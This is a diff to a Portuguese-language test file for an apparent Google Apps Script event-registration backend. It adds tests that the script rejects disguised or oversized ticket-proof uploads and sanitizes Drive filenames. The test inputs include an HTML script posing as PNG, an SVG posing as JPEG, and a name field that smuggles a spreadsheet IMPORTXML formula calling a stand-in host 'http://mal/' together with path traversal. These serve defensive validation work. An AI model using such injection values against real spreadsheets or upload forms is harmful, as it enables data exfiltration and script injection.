@@ -22,19 +22,42 @@ function planilhaFalsa(linhas) {
   return sheet;
 }
 
-/* Carrega o Codigo.gs com as APIs do Google substituídas por stubs. */
-function carregar(sheet) {
+/* Carrega o Codigo.gs com as APIs do Google substituídas por stubs.
+   `drive` recebe os arquivos que o script tentou gravar. */
+function carregar(sheet, drive) {
+  const arquivos = drive || [];
   const src = fs.readFileSync(path.join(__dirname, 'Codigo.gs'), 'utf8');
+  const pasta = {
+    createFile: (blob) => {
+      arquivos.push(blob);
+      return { getUrl: () => 'https://drive.google.com/file/' + encodeURIComponent(blob.nome) };
+    },
+  };
   const ctx = {
     SpreadsheetApp: { getActiveSpreadsheet: () => ({ getSheetByName: () => sheet, insertSheet: () => sheet }) },
     ContentService: { MimeType: { JSON: 'json' },
       createTextOutput: (s) => ({ setMimeType: () => JSON.parse(s) }) },
     LockService: { getScriptLock: () => ({ waitLock: () => {}, releaseLock: () => {} }) },
+    DriveApp: { getFoldersByName: () => ({ hasNext: () => false }), createFolder: () => pasta },
+    Utilities: {
+      // o base64Decode de verdade devolve bytes com sinal (-1 no lugar de 0xff)
+      base64Decode: (b64) => Array.from(Buffer.from(String(b64), 'base64'))
+        .map((b) => (b > 127 ? b - 256 : b)),
+      newBlob: (bytes, tipo, nome) => ({ bytes, tipo, nome }),
+    },
   };
-  const fn = new Function('SpreadsheetApp', 'ContentService', 'LockService',
-    src + '\nreturn { doPost, doGet, contar, jaInscrito, idadeNoEvento };');
-  return fn(ctx.SpreadsheetApp, ctx.ContentService, ctx.LockService);
+  const fn = new Function('SpreadsheetApp', 'ContentService', 'LockService', 'DriveApp', 'Utilities',
+    src + '\nreturn { doPost, doGet, contar, jaInscrito, idadeNoEvento, conferirComprovante };');
+  return fn(ctx.SpreadsheetApp, ctx.ContentService, ctx.LockService, ctx.DriveApp, ctx.Utilities);
 }
+
+/* Um comprovante que começa como PDF de verdade. */
+const b64 = (buf) => Buffer.from(buf).toString('base64');
+const COMPROVANTE_OK = {
+  nome: 'ingresso-sympla.pdf',
+  tipo: 'application/pdf',
+  dados: b64('%PDF-1.4 ingresso'),
+};
 
 const valido = (extra) => Object.assign({
   nome: 'Maria da Silva',
@@ -46,6 +69,7 @@ const valido = (extra) => Object.assign({
   aceite: true,
   sobrenome: '',
   torneios: ['pokemon-standard'],
+  comprovante: COMPROVANTE_OK,
 }, extra || {});
 
 const post = (api, corpo) => api.doPost({ postData: { contents: JSON.stringify(corpo) } });
@@ -53,8 +77,8 @@ const post = (api, corpo) => api.doPost({ postData: { contents: JSON.stringify(c
 /* ------------------------------------------------------------------------ */
 test('idade é calculada no dia do evento, não no dia da inscrição', () => {
   const api = carregar(planilhaFalsa());
-  assert.strictEqual(api.idadeNoEvento('2008-12-17'), 18); // faz 18 na véspera
-  assert.strictEqual(api.idadeNoEvento('2008-12-19'), 17); // faz 18 depois do evento
+  assert.strictEqual(api.idadeNoEvento('2009-01-08'), 18); // faz 18 na véspera
+  assert.strictEqual(api.idadeNoEvento('2009-01-10'), 17); // faz 18 depois do evento
   assert.strictEqual(api.idadeNoEvento('nao-e-data'), null);
 });
 
@@ -156,4 +180,76 @@ test('torneio inventado é recusado', () => {
   const r = post(carregar(sheet), valido({ torneios: ['nao-existe'] }));
   assert.strictEqual(r.ok, false);
   assert.strictEqual(sheet._dados.length, 0);
+});
+
+test('o link do comprovante vai parar na planilha', () => {
+  const sheet = planilhaFalsa();
+  const drive = [];
+  const r = post(carregar(sheet, drive), valido());
+  assert.strictEqual(r.ok, true);
+  assert.strictEqual(drive.length, 1, 'o arquivo tinha que ir para o Drive');
+  assert.strictEqual(drive[0].tipo, 'application/pdf');
+  assert.match(sheet._dados[0][10], /^https:\/\/drive\.google\.com\//);
+});
+
+test('inscrição sem comprovante é recusada', () => {
+  for (const vazio of [undefined, null, '', 'texto']) {
+    const sheet = planilhaFalsa();
+    const drive = [];
+    const r = post(carregar(sheet, drive), valido({ comprovante: vazio }));
+    assert.strictEqual(r.ok, false, `comprovante ${JSON.stringify(vazio)} deveria ser recusado`);
+    assert.strictEqual(sheet._dados.length, 0);
+    assert.strictEqual(drive.length, 0);
+  }
+});
+
+test('arquivo que mente sobre o tipo não entra no Drive', () => {
+  const casos = [
+    ['html se dizendo PNG', { tipo: 'image/png', dados: b64('<html><script>roubo()</script>') }],
+    ['svg se dizendo JPG',  { tipo: 'image/jpeg', dados: b64('<svg xmlns="http://www.w3.org/2000/svg">') }],
+    ['tipo não aceito',     { tipo: 'text/html', dados: b64('<html>') }],
+    ['base64 quebrado',     { tipo: 'application/pdf', dados: '!!!!' }],
+  ];
+  for (const [rotulo, troca] of casos) {
+    const sheet = planilhaFalsa();
+    const drive = [];
+    const r = post(carregar(sheet, drive), valido({ comprovante: Object.assign({ nome: 'x' }, troca) }));
+    assert.strictEqual(r.ok, false, rotulo + ' deveria ser recusado');
+    assert.strictEqual(sheet._dados.length, 0, rotulo + ' não pode gravar na planilha');
+    assert.strictEqual(drive.length, 0, rotulo + ' não pode ir para o Drive');
+  }
+});
+
+test('PNG, JPG e WebP de verdade são aceitos', () => {
+  const reais = {
+    'image/png':  [0x89, 0x50, 0x4e, 0x47, 13, 10, 26, 10],
+    'image/jpeg': [0xff, 0xd8, 0xff, 0xe0, 0, 16],
+    'image/webp': [0x52, 0x49, 0x46, 0x46, 0, 0, 0, 0, 0x57, 0x45, 0x42, 0x50],
+  };
+  for (const tipo of Object.keys(reais)) {
+    const sheet = planilhaFalsa();
+    const r = post(carregar(sheet, []), valido({
+      comprovante: { nome: 'print', tipo: tipo, dados: b64(Buffer.from(reais[tipo])) },
+    }));
+    assert.strictEqual(r.ok, true, tipo + ' deveria ser aceito');
+  }
+});
+
+test('comprovante acima de 5 MB é recusado', () => {
+  const sheet = planilhaFalsa();
+  const drive = [];
+  const gordo = Buffer.concat([Buffer.from('%PDF-1.4'), Buffer.alloc(5 * 1024 * 1024)]);
+  const r = post(carregar(sheet, drive), valido({
+    comprovante: { nome: 'enorme.pdf', tipo: 'application/pdf', dados: gordo.toString('base64') },
+  }));
+  assert.strictEqual(r.ok, false);
+  assert.match(r.erro, /5 MB/);
+  assert.strictEqual(drive.length, 0);
+});
+
+test('nome com fórmula não contamina o nome do arquivo no Drive', () => {
+  const sheet = planilhaFalsa();
+  const drive = [];
+  post(carregar(sheet, drive), valido({ nome: '=IMPORTXML("http://mal/","//a") /../etc' }));
+  assert.ok(!/[=("]/.test(drive[0].nome), `nome de arquivo perigoso: ${drive[0].nome}`);
 });
